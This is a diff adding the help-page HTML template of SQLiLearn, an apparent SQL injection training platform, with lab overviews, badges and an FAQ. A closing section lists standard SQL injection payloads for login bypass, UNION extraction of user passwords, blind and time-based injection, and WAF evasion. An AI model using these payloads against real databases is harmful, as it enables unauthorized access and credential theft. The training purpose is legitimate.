@@ -1,0 +1,436 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Help & Documentation - SQLiLearn</title>
+    <link rel="stylesheet" href="{{ url_for('static', filename='styles.css') }}">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        .help-section {
+            background: #1a1d29;
+            border-radius: 12px;
+            padding: 2rem;
+            margin-bottom: 2rem;
+        }
+
+        .help-section h2 {
+            color: #4facfe;
+            margin-bottom: 1rem;
+            font-size: 1.5rem;
+        }
+
+        .help-section h3 {
+            color: #f8f9fa;
+            margin-top: 1.5rem;
+            margin-bottom: 0.75rem;
+            font-size: 1.2rem;
+        }
+
+        .help-section p {
+            color: #cbd5e0;
+            line-height: 1.6;
+            margin-bottom: 1rem;
+        }
+
+        .help-section ul, .help-section ol {
+            color: #cbd5e0;
+            line-height: 1.8;
+            margin-left: 1.5rem;
+            margin-bottom: 1rem;
+        }
+
+        .help-section li {
+            margin-bottom: 0.5rem;
+        }
+
+        .help-section code {
+            background: #0f1419;
+            padding: 0.2rem 0.5rem;
+            border-radius: 4px;
+            color: #4facfe;
+            font-family: 'Courier New', monospace;
+        }
+
+        .help-section pre {
+            background: #0f1419;
+            padding: 1rem;
+            border-radius: 8px;
+            overflow-x: auto;
+            margin: 1rem 0;
+        }
+
+        .help-section pre code {
+            background: none;
+            padding: 0;
+        }
+
+        .faq-item {
+            background: #0f1419;
+            border-radius: 8px;
+            padding: 1.25rem;
+            margin-bottom: 1rem;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .faq-item:hover {
+            background: #151b26;
+        }
+
+        .faq-question {
+            color: #4facfe;
+            font-weight: 600;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .faq-answer {
+            color: #cbd5e0;
+            margin-top: 1rem;
+            line-height: 1.6;
+            display: none;
+        }
+
+        .faq-item.active .faq-answer {
+            display: block;
+        }
+
+        .faq-item.active .faq-icon {
+            transform: rotate(180deg);
+        }
+
+        .faq-icon {
+            transition: transform 0.3s ease;
+            font-size: 1.2rem;
+        }
+
+        .badge-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+            gap: 1rem;
+            margin-top: 1rem;
+        }
+
+        .badge-card {
+            background: #0f1419;
+            border-radius: 8px;
+            padding: 1rem;
+            text-align: center;
+        }
+
+        .badge-icon {
+            font-size: 2.5rem;
+            margin-bottom: 0.5rem;
+        }
+
+        .badge-name {
+            color: #f8f9fa;
+            font-weight: 600;
+            margin-bottom: 0.25rem;
+        }
+
+        .badge-desc {
+            color: #cbd5e0;
+            font-size: 0.85rem;
+        }
+
+        .back-btn {
+            margin-bottom: 2rem;
+        }
+    </style>
+</head>
+<body>
+    <!-- Navigation Bar -->
+    <nav class="navbar">
+        <div class="navbar-content">
+            <a href="{{ url_for('dashboard') }}" class="navbar-brand">
+                <span>🛡️</span>
+                SQLiLearn
+            </a>
+            <div class="navbar-user">
+                <a href="{{ url_for('dashboard') }}" class="btn btn-secondary btn-small" style="margin-right: 0.5rem;">📊 Dashboard</a>
+                <a href="{{ url_for('leaderboard') }}" class="btn btn-secondary btn-small" style="margin-right: 0.5rem;">🏆 Leaderboard</a>
+                <button class="btn btn-secondary btn-small" onclick="logout()">Logout</button>
+            </div>
+        </div>
+    </nav>
+
+    <div class="container">
+        <div class="back-btn">
+            <a href="{{ url_for('dashboard') }}" class="btn btn-secondary">← Back to Dashboard</a>
+        </div>
+
+        <h1 style="color: #4facfe; margin-bottom: 2rem;">📖 Help & Documentation</h1>
+
+        <!-- Getting Started -->
+        <div class="help-section">
+            <h2>🚀 Getting Started</h2>
+            <p>Welcome to SQLiLearn! This platform helps you learn SQL injection techniques in a safe, educational environment.</p>
+
+            <h3>How It Works</h3>
+            <ol>
+                <li><strong>Choose a Lab:</strong> Browse 10 progressive labs from beginner to intermediate level</li>
+                <li><strong>Learn Theory:</strong> Read interactive tutorials with step-by-step explanations</li>
+                <li><strong>Practice:</strong> Use vulnerable app simulators to apply what you've learned</li>
+                <li><strong>Test Knowledge:</strong> Take quizzes to reinforce understanding</li>
+                <li><strong>Submit Flags:</strong> Capture flags to complete labs and earn points</li>
+                <li><strong>Track Progress:</strong> Monitor your completion and compete on the leaderboard</li>
+            </ol>
+
+            <h3>Platform Features</h3>
+            <ul>
+                <li><strong>Interactive Tutorials:</strong> Step-by-step guides with code examples</li>
+                <li><strong>Vulnerable Apps:</strong> Safe simulation environments for each lab</li>
+                <li><strong>Progressive Hints:</strong> Get help when stuck with 4-level hint system</li>
+                <li><strong>Quiz System:</strong> 30 questions (3 per lab) with explanations</li>
+                <li><strong>Badges:</strong> Earn achievements for completing challenges</li>
+                <li><strong>Leaderboard:</strong> Compete with other learners</li>
+            </ul>
+        </div>
+
+        <!-- Lab Overview -->
+        <div class="help-section">
+            <h2>🔬 Lab Overview</h2>
+
+            <h3>Available Labs</h3>
+            <ol>
+                <li><strong>Lab 1: Login Bypass</strong> - Basic authentication bypass using OR logic</li>
+                <li><strong>Lab 2: UNION-Based SQLi</strong> - Data extraction with UNION SELECT</li>
+                <li><strong>Lab 3: Error-Based SQLi</strong> - Information leakage through error messages</li>
+                <li><strong>Lab 4: Blind SQLi</strong> - Boolean-based blind injection techniques</li>
+                <li><strong>Lab 5: Time-Based Blind SQLi</strong> - Using time delays to infer data</li>
+                <li><strong>Lab 6: Second-Order SQLi</strong> - Stored injection attacks</li>
+                <li><strong>Lab 7: Advanced UNION Attacks</strong> - Database enumeration with information_schema</li>
+                <li><strong>Lab 8: Out-of-Band SQLi</strong> - Data exfiltration via DNS/HTTP</li>
+                <li><strong>Lab 9: WAF Bypass Techniques</strong> - Evading Web Application Firewalls</li>
+                <li><strong>Lab 10: Final Challenge</strong> - Multi-stage comprehensive assessment</li>
+            </ol>
+
+            <h3>Lab Structure</h3>
+            <p>Each lab contains:</p>
+            <ul>
+                <li><strong>📚 Tutorial Tab:</strong> Interactive lessons with code examples</li>
+                <li><strong>❓ Quiz Tab:</strong> Test your knowledge with 3 questions</li>
+                <li><strong>💡 Hints Tab:</strong> Progressive hints if you get stuck</li>
+                <li><strong>🎯 Objectives:</strong> Clear learning goals for the lab</li>
+                <li><strong>🔐 Vulnerable App:</strong> Practice environment (right panel)</li>
+                <li><strong>🚩 Flag Submission:</strong> Submit captured flags to complete lab</li>
+            </ul>
+        </div>
+
+        <!-- Badge System -->
+        <div class="help-section">
+            <h2>🏅 Badge System</h2>
+            <p>Earn badges by completing challenges and reaching milestones!</p>
+
+            <h3>Badge Categories</h3>
+            <div class="badge-grid">
+                <div class="badge-card">
+                    <div class="badge-icon">🎯</div>
+                    <div class="badge-name">Milestone Badges</div>
+                    <div class="badge-desc">Complete 1, 5, or all 10 labs</div>
+                </div>
+                <div class="badge-card">
+                    <div class="badge-icon">💎</div>
+                    <div class="badge-name">Score Badges</div>
+                    <div class="badge-desc">Earn 500, 1000, or 2000 points</div>
+                </div>
+                <div class="badge-card">
+                    <div class="badge-icon">📚</div>
+                    <div class="badge-name">Quiz Badges</div>
+                    <div class="badge-desc">Answer quizzes correctly</div>
+                </div>
+                <div class="badge-card">
+                    <div class="badge-icon">🔓</div>
+                    <div class="badge-name">Lab Badges</div>
+                    <div class="badge-desc">Complete specific labs</div>
+                </div>
+            </div>
+
+            <p style="margin-top: 1.5rem;"><strong>Total Available:</strong> 18 badges to collect</p>
+            <p>View your earned badges on the Dashboard!</p>
+        </div>
+
+        <!-- FAQ -->
+        <div class="help-section">
+            <h2>❓ Frequently Asked Questions</h2>
+
+            <div class="faq-item" onclick="toggleFAQ(this)">
+                <div class="faq-question">
+                    How do I complete a lab?
+                    <span class="faq-icon">▼</span>
+                </div>
+                <div class="faq-answer">
+                    1. Read the tutorial to understand the technique<br>
+                    2. Practice in the vulnerable app simulator<br>
+                    3. Capture the flag from the vulnerable app<br>
+                    4. Submit the flag in the "Submit Your Flag" box<br>
+                    5. Optionally, take the quiz to test your knowledge
+                </div>
+            </div>
+
+            <div class="faq-item" onclick="toggleFAQ(this)">
+                <div class="faq-question">
+                    What is a flag?
+                    <span class="faq-icon">▼</span>
+                </div>
+                <div class="faq-answer">
+                    A flag is a unique code (e.g., <code>FLAG{SQL_1NJ3CT10N_B4S1CS}</code>) that proves you successfully exploited the vulnerability. You'll receive the flag after successfully completing the challenge in the vulnerable app.
+                </div>
+            </div>
+
+            <div class="faq-item" onclick="toggleFAQ(this)">
+                <div class="faq-question">
+                    How does the hint system work?
+                    <span class="faq-icon">▼</span>
+                </div>
+                <div class="faq-answer">
+                    Each lab has 4 progressive hints:<br>
+                    • <strong>Hint 1:</strong> Conceptual understanding<br>
+                    • <strong>Hint 2:</strong> Technical approach<br>
+                    • <strong>Hint 3:</strong> Specific technique<br>
+                    • <strong>Hint 4:</strong> Complete solution<br>
+                    Start with Hint 1 and progress as needed.
+                </div>
+            </div>
+
+            <div class="faq-item" onclick="toggleFAQ(this)">
+                <div class="faq-question">
+                    Are the vulnerable apps real?
+                    <span class="faq-icon">▼</span>
+                </div>
+                <div class="faq-answer">
+                    The vulnerable apps are <strong>simulated environments</strong> designed for educational purposes. They mimic real SQL injection vulnerabilities but are completely safe and isolated. Your actions cannot affect any real systems.
+                </div>
+            </div>
+
+            <div class="faq-item" onclick="toggleFAQ(this)">
+                <div class="faq-question">
+                    How are points calculated?
+                    <span class="faq-icon">▼</span>
+                </div>
+                <div class="faq-answer">
+                    Points are awarded based on lab difficulty:<br>
+                    • Labs 1-3: 100-150 points each<br>
+                    • Labs 4-6: 200-250 points each<br>
+                    • Labs 7-9: 250-300 points each<br>
+                    • Lab 10: 500 points<br>
+                    Additional points from badges and quiz performance.
+                </div>
+            </div>
+
+            <div class="faq-item" onclick="toggleFAQ(this)">
+                <div class="faq-question">
+                    Can I redo labs after completion?
+                    <span class="faq-icon">▼</span>
+                </div>
+                <div class="faq-answer">
+                    Yes! You can revisit any lab anytime to review the material, practice again, or retake quizzes. However, you'll only earn points once per lab.
+                </div>
+            </div>
+
+            <div class="faq-item" onclick="toggleFAQ(this)">
+                <div class="faq-question">
+                    What is the leaderboard based on?
+                    <span class="faq-icon">▼</span>
+                </div>
+                <div class="faq-answer">
+                    The leaderboard ranks users by:<br>
+                    1. Total score (primary)<br>
+                    2. Number of completed labs (tiebreaker)<br>
+                    3. Quiz performance (additional metric)<br>
+                    Admin users are excluded from the leaderboard.
+                </div>
+            </div>
+
+            <div class="faq-item" onclick="toggleFAQ(this)">
+                <div class="faq-question">
+                    Is this platform safe to use?
+                    <span class="faq-icon">▼</span>
+                </div>
+                <div class="faq-answer">
+                    <strong>Absolutely!</strong> All vulnerable applications are simulated and run in a controlled environment. Your learning activities are completely isolated and cannot harm any real systems. The platform is designed exclusively for educational purposes.
+                </div>
+            </div>
+        </div>
+
+        <!-- Common SQL Injection Payloads -->
+        <div class="help-section">
+            <h2>💻 Common SQL Injection Payloads</h2>
+
+            <h3>Authentication Bypass</h3>
+            <pre><code>admin' OR '1'='1'--
+admin'--
+' OR 1=1--
+" OR ""="
+admin' OR 'x'='x</code></pre>
+
+            <h3>UNION-Based Extraction</h3>
+            <pre><code>' UNION SELECT 1,2,3--
+' UNION SELECT username, password, NULL FROM users--
+' UNION SELECT table_name FROM information_schema.tables--</code></pre>
+
+            <h3>Error-Based</h3>
+            <pre><code>1' AND extractvalue(1, concat(0x7e, database()))--
+1' AND updatexml(1, concat(0x7e, version()), 1)--</code></pre>
+
+            <h3>Blind SQLi</h3>
+            <pre><code>1' AND 1=1--  (True condition)
+1' AND 1=2--  (False condition)
+1' AND ASCII(SUBSTRING(password,1,1))>100--</code></pre>
+
+            <h3>Time-Based</h3>
+            <pre><code>1' AND SLEEP(5)--
+1' AND IF(1=1, SLEEP(5), 0)--</code></pre>
+
+            <h3>WAF Bypass</h3>
+            <pre><code>UnIoN SeLeCt (case variation)
+UN/**/ION SE/**/LECT (comment injection)
+%55NION %53ELECT (URL encoding)</code></pre>
+        </div>
+
+        <!-- Support -->
+        <div class="help-section">
+            <h2>📞 Support & Feedback</h2>
+            <p>Need help? Here's how to get support:</p>
+            <ul>
+                <li><strong>Technical Issues:</strong> Contact your administrator</li>
+                <li><strong>Learning Questions:</strong> Use the hints system in each lab</li>
+                <li><strong>Feedback:</strong> Share your experience to improve the platform</li>
+            </ul>
+
+            <p style="margin-top: 1.5rem;"><strong>Remember:</strong> This platform is for educational purposes only. Never use these techniques on unauthorized systems.</p>
+        </div>
+    </div>
+
+    <script src="{{ url_for('static', filename='app.js') }}"></script>
+    <script>
+        function toggleFAQ(element) {
+            element.classList.toggle('active');
+        }
+
+        function logout() {
+            fetch('/api/logout', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                }
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.success) {
+                    window.location.href = '/login';
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                window.location.href = '/login';
+            });
+        }
+    </script>
+</body>
+</html>
